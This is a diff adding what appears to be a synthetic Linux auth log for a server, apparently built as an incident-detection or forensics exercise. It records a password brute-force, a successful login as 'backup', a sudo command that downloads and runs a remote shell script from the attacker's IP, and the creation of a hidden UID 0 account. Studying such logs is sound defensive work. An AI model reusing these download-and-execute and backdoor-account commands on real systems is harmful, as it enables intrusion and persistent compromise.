@@ -1,0 +1,60 @@
+Nov  2 06:25:00 web-prod-01 CRON[1800]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)
+Nov  2 09:02:11 web-prod-01 sshd[1801]: Accepted publickey for deploy from 10.0.0.15 port 51234 ssh2: RSA SHA256:q3Zk2vO0nXbL
+Nov  2 09:02:11 web-prod-01 sshd[1802]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  2 09:04:00 web-prod-01 sudo[1803]:   deploy : TTY=pts/0 ; PWD=/srv/app ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov  2 10:12:03 web-prod-01 sshd[1804]: Failed password for deploy from 10.0.0.15 port 51302 ssh2
+Nov  2 10:12:09 web-prod-01 sshd[1805]: Failed password for deploy from 10.0.0.15 port 51302 ssh2
+Nov  2 10:12:15 web-prod-01 sshd[1806]: Accepted password for deploy from 10.0.0.15 port 51302 ssh2
+Nov  2 12:30:00 web-prod-01 CRON[1807]: (root) CMD (/usr/local/bin/backup.sh --daily)
+Nov  2 14:41:54 web-prod-01 sshd[1808]: Accepted publickey for e.sahin from 10.0.0.31 port 49822 ssh2: ED25519 SHA256:Fx81kq
+Nov  2 14:43:00 web-prod-01 sudo[1809]:   e.sahin : TTY=pts/1 ; PWD=/home/e.sahin ; USER=root ; COMMAND=/usr/bin/apt-get update
+Nov  2 17:58:02 web-prod-01 sshd[1810]: pam_unix(sshd:session): session closed for user deploy
+Nov  2 18:05:00 web-prod-01 sshd[1811]: pam_unix(sshd:session): session closed for user e.sahin
+Nov  3 02:13:05 web-prod-01 sshd[1812]: Failed password for root from 185.220.101.47 port 60671 ssh2
+Nov  3 02:13:19 web-prod-01 sshd[1813]: Failed password for invalid user admin from 185.220.101.47 port 50971 ssh2
+Nov  3 02:13:34 web-prod-01 sshd[1814]: Failed password for invalid user test from 185.220.101.47 port 47062 ssh2
+Nov  3 02:13:43 web-prod-01 sshd[1815]: Failed password for invalid user oracle from 185.220.101.47 port 60142 ssh2
+Nov  3 02:13:59 web-prod-01 sshd[1816]: Failed password for invalid user ubuntu from 185.220.101.47 port 59686 ssh2
+Nov  3 02:14:10 web-prod-01 sshd[1817]: Failed password for postgres from 185.220.101.47 port 50044 ssh2
+Nov  3 02:14:21 web-prod-01 sshd[1818]: Failed password for backup from 185.220.101.47 port 48589 ssh2
+Nov  3 02:14:30 web-prod-01 sshd[1819]: Failed password for root from 185.220.101.47 port 41267 ssh2
+Nov  3 02:14:41 web-prod-01 sshd[1820]: Failed password for invalid user admin from 185.220.101.47 port 46988 ssh2
+Nov  3 02:14:51 web-prod-01 sshd[1821]: Failed password for invalid user test from 185.220.101.47 port 54081 ssh2
+Nov  3 02:15:02 web-prod-01 sshd[1822]: Failed password for invalid user oracle from 185.220.101.47 port 51937 ssh2
+Nov  3 02:15:19 web-prod-01 sshd[1823]: Failed password for invalid user ubuntu from 185.220.101.47 port 62855 ssh2
+Nov  3 02:15:35 web-prod-01 sshd[1824]: Failed password for postgres from 185.220.101.47 port 53881 ssh2
+Nov  3 02:15:50 web-prod-01 sshd[1825]: Failed password for backup from 185.220.101.47 port 50528 ssh2
+Nov  3 02:16:02 web-prod-01 sshd[1826]: Failed password for root from 185.220.101.47 port 52718 ssh2
+Nov  3 02:16:17 web-prod-01 sshd[1827]: Failed password for invalid user admin from 185.220.101.47 port 50893 ssh2
+Nov  3 02:16:27 web-prod-01 sshd[1828]: Failed password for invalid user test from 185.220.101.47 port 50000 ssh2
+Nov  3 02:16:40 web-prod-01 sshd[1829]: Failed password for invalid user oracle from 185.220.101.47 port 57506 ssh2
+Nov  3 02:16:56 web-prod-01 sshd[1830]: Failed password for invalid user ubuntu from 185.220.101.47 port 56066 ssh2
+Nov  3 02:17:06 web-prod-01 sshd[1831]: Failed password for postgres from 185.220.101.47 port 62736 ssh2
+Nov  3 02:17:20 web-prod-01 sshd[1832]: Failed password for backup from 185.220.101.47 port 43280 ssh2
+Nov  3 02:17:29 web-prod-01 sshd[1833]: Failed password for root from 185.220.101.47 port 47777 ssh2
+Nov  3 02:17:44 web-prod-01 sshd[1834]: Failed password for invalid user admin from 185.220.101.47 port 48863 ssh2
+Nov  3 02:17:55 web-prod-01 sshd[1835]: Failed password for invalid user test from 185.220.101.47 port 60909 ssh2
+Nov  3 02:18:10 web-prod-01 sshd[1836]: Failed password for invalid user oracle from 185.220.101.47 port 51303 ssh2
+Nov  3 02:18:23 web-prod-01 sshd[1837]: Failed password for invalid user ubuntu from 185.220.101.47 port 53106 ssh2
+Nov  3 02:18:32 web-prod-01 sshd[1838]: Failed password for postgres from 185.220.101.47 port 59070 ssh2
+Nov  3 02:18:44 web-prod-01 sshd[1839]: Failed password for backup from 185.220.101.47 port 40531 ssh2
+Nov  3 02:19:00 web-prod-01 sshd[1840]: Failed password for root from 185.220.101.47 port 58405 ssh2
+Nov  3 02:19:14 web-prod-01 sshd[1841]: Failed password for invalid user admin from 185.220.101.47 port 45104 ssh2
+Nov  3 02:19:27 web-prod-01 sshd[1842]: Failed password for invalid user test from 185.220.101.47 port 55260 ssh2
+Nov  3 02:19:39 web-prod-01 sshd[1843]: Failed password for invalid user oracle from 185.220.101.47 port 47310 ssh2
+Nov  3 02:19:48 web-prod-01 sshd[1844]: Failed password for invalid user ubuntu from 185.220.101.47 port 60217 ssh2
+Nov  3 02:19:58 web-prod-01 sshd[1845]: Failed password for postgres from 185.220.101.47 port 61367 ssh2
+Nov  3 02:20:14 web-prod-01 sshd[1846]: Failed password for backup from 185.220.101.47 port 49150 ssh2
+Nov  3 02:20:25 web-prod-01 sshd[1847]: Failed password for root from 185.220.101.47 port 54829 ssh2
+Nov  3 02:20:35 web-prod-01 sshd[1848]: Failed password for invalid user admin from 185.220.101.47 port 47782 ssh2
+Nov  3 02:22:41 web-prod-01 sshd[1849]: Accepted password for backup from 185.220.101.47 port 40022 ssh2
+Nov  3 02:22:41 web-prod-01 sshd[1850]: pam_unix(sshd:session): session opened for user backup(uid=34) by (uid=0)
+Nov  3 02:24:10 web-prod-01 sudo[1851]:   backup : TTY=pts/0 ; PWD=/var/backups ; USER=root ; COMMAND=/usr/bin/wget http://185.220.101.47/x.sh -O /tmp/.x.sh
+Nov  3 02:24:33 web-prod-01 sudo[1852]:   backup : TTY=pts/0 ; PWD=/var/backups ; USER=root ; COMMAND=/bin/bash /tmp/.x.sh
+Nov  3 02:25:02 web-prod-01 useradd[1853]: new user: name=sysupd, UID=0, GID=0, home=/home/sysupd, shell=/bin/bash, from=/dev/pts/0
+Nov  3 02:25:40 web-prod-01 passwd[1854]: pam_unix(passwd:chauthtok): password changed for sysupd
+Nov  3 02:31:15 web-prod-01 sshd[1855]: Disconnected from user backup 185.220.101.47 port 40022
+Nov  3 02:31:15 web-prod-01 sshd[1856]: pam_unix(sshd:session): session closed for user backup
+Nov  3 09:01:44 web-prod-01 sshd[1857]: Accepted publickey for deploy from 10.0.0.15 port 52011 ssh2: RSA SHA256:q3Zk2vO0nXbL
+Nov  3 09:01:44 web-prod-01 sshd[1858]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  3 09:07:00 web-prod-01 sudo[1859]:   deploy : TTY=pts/0 ; PWD=/srv/app ; USER=root ; COMMAND=/usr/bin/tail -n 200 /var/log/auth.log
